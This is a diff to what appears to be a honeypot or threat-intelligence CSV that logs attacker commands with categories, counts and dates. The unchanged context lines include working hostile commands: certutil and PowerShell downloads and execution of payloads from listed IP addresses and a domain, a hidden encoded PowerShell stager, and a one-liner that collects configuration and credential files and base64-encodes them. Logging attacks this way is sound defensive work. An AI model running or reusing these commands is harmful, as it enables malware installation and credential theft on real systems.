@@ -4359,6 +4359,7 @@ certutil -urlcache -split -f http://13.140.160.168/images/SyncHost.exe C:\Window
 certutil -urlcache -split -f http://92.255.247.17/images/SyncHost.exe C:\Windows\Temp\SyncHost.exe,download,2,1,2026-12-17,2026-12-17,llm
 certutil -urlcache -split -f https://nrastar.com/sys/SyncHost.exe C:\Windows\Temp\SyncHost.exe,download,2,1,2026-12-17,2026-12-17,llm
 cmd /c echo https://87.237.225.248/images/abc.txt > C:\Windows\Temp\sources.txt,download,2,1,2026-12-17,2026-12-17,canned
+powershell (Get-CimInstance Win32_ComputerSystem).Domain,other,2,1,2026-12-21,2026-12-21,llm
 "powershell -nop -c ""$o=@();foreach($f in @('C:\Windows\System32\inetsrv\config\applicationHost.config','C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config','C:\Windows\Microsoft.NET\Framework\v4.0.30319\Config\machine.config')){if(Test-Path $f){$o+=('#FILE'+$f);$o+=[IO.File]::ReadAllText($f)}};$dr=(gdr -PSProvider FileSystem).Name|sort -Unique;foreach($d in $dr){if($d -ne 'C'){if(Test-Path ($d+':\')){gci ($d+':\') -Recurse -Include *.config,*.env,*.json,*.xml,*.ini -EA 0|select -First 60|%{$o+=('#FILE'+$_.FullName);try{$o+=[IO.File]::ReadAllText($_.FullName)}catch{}}}}};foreach($r in @('C:\inetpub','C:\wwwroot','C:\sites','C:\Users','C:\ProgramData')){if(Test-Path $r){gci $r -Recurse -Include *.config,*.env,*.json,*.xml,*.ini -EA 0|select -First 50|%{$o+=('#FILE'+$_.FullName);try{$o+=[IO.File]::ReadAllText($_.FullName)}catch{}}}};[Console]::Out.Write([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($o-join[char]10)))""",credential access,2,1,2026-12-20,2026-12-20,canned
 "powershell -nop -c ""$o=@();foreach($f in @('C:\Windows\System32\inetsrv\config\applicationHost.config','C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config','C:\Windows\Microsoft.NET\Framework\v4.0.30319\Config\machine.config')){if(Test-Path $f){$o+=('#FILE'+$f);$o+=[IO.File]::ReadAllText($f)}};foreach($r in @('C:\inetpub\wwwroot','C:\wwwroot','D:\wwwroot','C:\sites','C:\inetpub')){if(Test-Path $r){gci $r -Recurse -Include *.config -EA 0|select -First 30|%{$o+=('#FILE'+$_.FullName);try{$o+=[IO.File]::ReadAllText($_.FullName)}catch{}}}};[Console]::Out.Write([Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes($o-join[char]10)))""",credential access,2,1,2026-12-20,2026-12-20,canned
 "powershell -nop -c ""Stop-Process -Name win -Force -ErrorAction SilentlyContinue; $p=$env:TEMP+'\win.exe'; try { (New-Object Net.WebClient).DownloadFile('http://160.119.71.127/bins/win.exe',$p); Start-Process $p; Write-Output GO } catch { Write-Output ('ERR='+$_.Exception.Message) }""",download,2,1,2026-12-15,2026-12-15,canned
@@ -4375,6 +4376,7 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 """powershell -NoP -W H -ExecutionPolicy Bypass -c ""$d='C:\ProgramData\WinMs';$null=New-Item -ItemType Directory -Force $d;if(-not(Test-Path $d)){$d=$env:TEMP+'\W'};$p=$d+'\h.ps1';$b=(New-Object Net.WebClient).DownloadString('http://108.181.168.179:80/a714b060f.aspx');$t=[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b));$t=$t.Replace('__RIG__','h<honeypot>_443');[IO.File]::WriteAllText($p,$t);([wmiclass]'Win32_Process').Create('powershell -NoP -W H -ExecutionPolicy Bypass -File '+$p)""""",download,1,1,2026-12-14,2026-12-14,canned
 %TEMP%\w0587f.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w19c82.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\w1b482.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w1bf82.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w1d21b.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w20bb9.cmd,other,1,1,2026-12-20,2026-12-20,canned
@@ -4384,7 +4386,10 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 %TEMP%\w2c7aa.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w37229.cmd,other,1,1,2026-12-20,2026-12-20,canned
 %TEMP%\w3f11e.cmd,other,1,1,2026-12-20,2026-12-20,llm
+%TEMP%\w4cd9c.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w4e8da.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\w53d29.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\w53e6f.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w59a01.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w5ab8c.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w65a48.cmd,other,1,1,2026-12-21,2026-12-21,llm
@@ -4392,6 +4397,7 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 %TEMP%\w6b12a.cmd,other,1,1,2026-12-20,2026-12-20,llm
 %TEMP%\w6b7e1.cmd,other,1,1,2026-12-20,2026-12-20,llm
 %TEMP%\w7cf39.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\w85074.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w8e5a8.cmd,other,1,1,2026-12-20,2026-12-20,canned
 %TEMP%\w9d56d.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\w9fd9e.cmd,other,1,1,2026-12-21,2026-12-21,llm
@@ -4411,6 +4417,7 @@ powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8Aa
 %TEMP%\wc5b72.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wc8759.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wcca16.cmd,other,1,1,2026-12-21,2026-12-21,llm
+%TEMP%\wcd4a5.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wce0cc.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wd4080.cmd,other,1,1,2026-12-21,2026-12-21,llm
 %TEMP%\wd5983.cmd,other,1,1,2026-12-21,2026-12-21,llm
